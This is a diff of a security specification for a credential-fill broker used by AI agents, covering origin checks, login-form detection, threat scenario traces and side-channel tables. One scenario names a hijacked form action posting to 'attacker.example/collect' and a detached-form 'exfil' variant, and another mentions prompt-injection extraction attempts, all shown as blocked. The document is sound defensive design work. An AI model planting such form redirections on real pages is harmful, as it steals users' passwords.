 | `CHALLENGE_DETECTED` | Known CAPTCHA widget frames/containers, `autocomplete="one-time-code"`, WebAuthn API invocation/prompt, or visible OTP/verification-code input. | **Zeroize immediately**; abort with `challenge_required` and hand back to user. |
 | `COMPLETE` | Post-submit navigation finished (or DOM updated) and no password input remains. In `local_browser` with `fill_only`, completes after password injection without submit. | Zeroized. |
 
-- **Origin re-verified at every transition:** Every transition into `DISCOVER_STEP`, `WAIT_TRANSITION`, `PASSWORD_STEP`, and `SUBMIT_AND_SETTLE` re-checks top-level origin and frame ancestry against the approved `exact_origin`. A cross-origin redirect to an unapproved identity provider aborts with `origin_mismatch`.
+- **Origin re-verified at every transition:** Every transition into `DISCOVER_STEP`, `WAIT_TRANSITION`, `PASSWORD_STEP`, and `SUBMIT_AND_SETTLE` re-checks top-level origin and frame ancestry against the approved `exact_origin`. A cross-origin redirect to an unapproved identity provider aborts with `origin_mismatch`. Re-verify live vault-lock, agent/login revocation, and `exact_origin ∈ item.origins` immediately before decrypting at `PASSWORD_STEP`.
 - **Non-leaking failure reporting:** If a multi-step flow fails at step 2, the MCP response returns only the fixed-template error code (e.g., `step_timeout`, `challenge_required`, `form_not_found`) — never which field values were submitted or how far the portal progressed. `step_reached` is recorded only in the local user audit log.
 
 ### 8.2 Timeouts
@@ -683,14 +701,14 @@ The broker discovers sign-in fields deterministically without accepting agent-su
    - Password: `input[autocomplete~="current-password"]`. Exclude `autocomplete="new-password"` (registration/password-change forms).
 2. **Secondary fallback:**
    - Password: `input[type="password"]` inside a visible form or sign-in container, provided no `new-password` / "confirm password" form signature dominates.
-   - Identifier: visible `input[type="email"]` or `input[type="text"]` within the same `<form>` when no `autocomplete` attribute is present.
+   - Identifier: visible `input[type="email"]` or `input[type="text"]` associated with the same form owner (`input.form`, honoring the HTML `form` attribute) when no `autocomplete` attribute is present.
 3. **Visibility and focusability checks (all MUST hold):**
    - Computed `display !== "none"`, `visibility !== "hidden"`, `opacity > 0`.
    - Bounding box width and height `> 0`, not positioned wholly off-screen (avoiding hidden honeypot fields).
    - Not `disabled`, not `readOnly`, not `aria-hidden="true"`, not inside a `hidden` or `inert` ancestor.
    - Element is focusable (passes hit-test or standard focusability checks within its frame).
 4. **Shadow DOM stance (v1):**
-   - Traverse **open** shadow roots up to a bounded depth (max depth `4`), applying identical origin, visibility, and form-`action` checks.
+   - Traverse **open** shadow roots up to a bounded depth (max depth `4`), applying identical origin, visibility, and form-owner/`action` checks.
    - **Closed** shadow roots are not pierced (the broker **MUST NOT** monkey-patch `Element.prototype.attachShadow` or inject global DOM shims). If the sign-in input resides inside a closed shadow root, abort cleanly with `form_not_found`.
 5. **Ambiguity rule:**
    - If more than one eligible password input exists (e.g., two stacked login forms or password + confirm-password), **MUST** abort with `ambiguous_form` rather than guess.
@@ -752,7 +770,7 @@ The scenarios below trace how the protocol stops representative attacks using ge
 ### 12.1 Scenario Traces
 
 - **Scenario 1 (Phishing lookalike):** Agent calls `request_fill` for `"Utility Portal - Home"` with `target_url: "https://portal-billing.example/login"`. Broker canonicalizes origin to `https://portal-billing.example`, fails exact match against `["https://portal.example.com"]`, logs `origin_rejected` (no query string), shows no prompt, performs no decryption, and returns `origin_not_allowed`.
-- **Scenario 2 (Mid-approval redirect):** Pre-approval passes for `https://portal.example.com/login`; broker shows approval UI and computes `approval_mac` over `(request_id, approval_nonce, agent_id, login_id, "https://portal.example.com", browser_session_id, ...)`. Before approval injection, page redirects to `https://portal-billing.example/signin` (or sets `<form action="https://attacker.example/collect">`). On Approve, broker re-reads live origin and form `action`, detects mismatch, consumes `approval_nonce` without decrypting, logs `fill_aborted`, and returns `origin_mismatch`.
+- **Scenario 2 (Mid-approval redirect):** Pre-approval passes for `https://portal.example.com/login`; broker freezes the displayed snapshot, shows the approval UI, and computes `approval_mac` over `(request_id, approval_nonce, agent_id, login_id, "https://portal.example.com", browser_session_id, isolation_mode, ..., capability_descriptor_sha256, lock_token_sha256, ...)`. Before approval injection, page redirects to `https://portal-billing.example/signin` (or sets `<form action="https://attacker.example/collect">` or associates the password input with a detached form via `form="exfil"`). On Approve, broker re-reads live origin and resolved form owner `action`/`formaction`, detects mismatch, consumes `approval_nonce` without decrypting, logs `fill_aborted`, and returns `origin_mismatch`.
 - **Scenario 3 (Prompt-injected extraction):** Malformed arguments or extra fields (`selector`, `eval`, `script`) fail with `invalid_request`. Errors return fixed static templates with no DOM/URL/value echo. On cloud browsers, preferred pre-handoff isolation blocks CDP/JS/screenshot/network access during fill and purges sign-in request logs; atomic fallback forces `atomic_fill_and_submit` and clears password inputs on stall/failure (with documented residual risk if concurrent observation is possible). Repeated probes trigger `rate_limited`.
 
 ## 13. Timing and Side-Channel Analysis
@@ -761,20 +779,20 @@ Protocol results and timing inherently disclose limited metadata. This specifica
 
 | Category | Status | Details |
 | --- | --- | --- |
-| Login metadata in `list_logins` | Intentionally revealed | Exactly the 6 allowlisted fields, including `agent_access_enabled`. |
+| Login metadata in `list_logins` | Intentionally revealed | Exactly the 5 allowlisted fields (`id`, `label`, `origins`, `account_identifier`, `tags`) for eligible web logins only (`deleted == false`, `agent_access.enabled == true`, permitted for `agent_id`, and non-empty `origins`). |
 | Approval outcome | Intentionally revealed | Distinct `approval_denied` vs. `approval_timeout` codes and human-scale wait latency. |
 | Broad abort class | Intentionally revealed | `origin_mismatch`, `form_not_found`, `ambiguous_form`, `challenge_required`, `capability_check_failed` so agents can stop retrying and ask the user. |
 | Password correctness | Site-response only | Broker provides **no** credential-correctness oracle beyond what the target site itself displays after submit completes. |
 | Password length / charset / prefix | **MUST NOT** be revealed | Fixed-template errors, no byte-length leaks, no partial fill reporting, constant-time `HMAC-SHA256` verification. |
 | Decryption / step progress | **MUST NOT** be revealed | `step_reached` stays in the local audit log only; errors do not distinguish whether password decryption ran before a generic `fill_failed` or `step_timeout`. |
-| Unlisted login existence | **MUST NOT** be revealed | Non-existent and hidden `login_id` values both return `login_not_found` via uniform error shaping. |
+| Unlisted login existence | **MUST NOT** be revealed | Non-existent, tombstoned, `agent_access.enabled == false`, denied, and non-web `login_id` values all return `login_not_found` via uniform error shaping. |
 
 ## 14. Open Questions and Maintainer Sign-Off
 
 | # | Question | Status |
 | --- | --- | --- |
 | 1 | Which candidate cloud browser providers meet the Section 7.2 capability matrix and can supply signed capability attestation? | Open — verify with providers before Phase 2. |
-| 2 | Should `agent_access_disabled` remain distinct from `login_not_found`, or collapse to a single code to reduce error surface (note `list_logins` already exposes `agent_access_enabled`)? | Open |
+| 2 | Should `agent_access_disabled` remain distinct from `login_not_found`, or collapse to a single code to reduce error surface? | **Resolved** — collapsed into `login_not_found` (and `agent_access_enabled` removed from `list_logins`) so `request_fill` cannot act as an existence oracle for hidden logins. |
 | 3 | Cross-origin federated sign-in (e.g., portal redirecting to a separate SSO origin listed in `origins`): should v1 strictly forbid cross-origin hops mid-flow or allow an explicit multi-origin approval list? | Open |
 | 4 | Exact OS-specific IPC and peer-credential packaging for the Topology A broker-to-browser channel (Unix socket on Linux/macOS vs. named pipe ACLs on Windows). | Open |
 | 5 | Retention policy for local audit logs and whether users may opt in to storing sanitized `intent_summary` text instead of `intent_summary_sha256` only. | Open |
@@ -784,5 +802,5 @@ Protocol results and timing inherently disclose limited metadata. This specifica
 
 | Role | Decision | Date | Notes |
 | --- | --- | --- | --- |
-| Repository maintainer | Pending | — | Review schemas, cloud isolation assumptions, and open questions #1–#6. |
+| Repository maintainer | Pending | — | Review schemas, cloud isolation assumptions, and open questions #1 and #3–#6 (question #2 resolved). |
 | Security reviewer | Pending | — | Confirm alignment with `docs/security/threat-model.md` and `docs/specs/vault-format-v1.md`. |
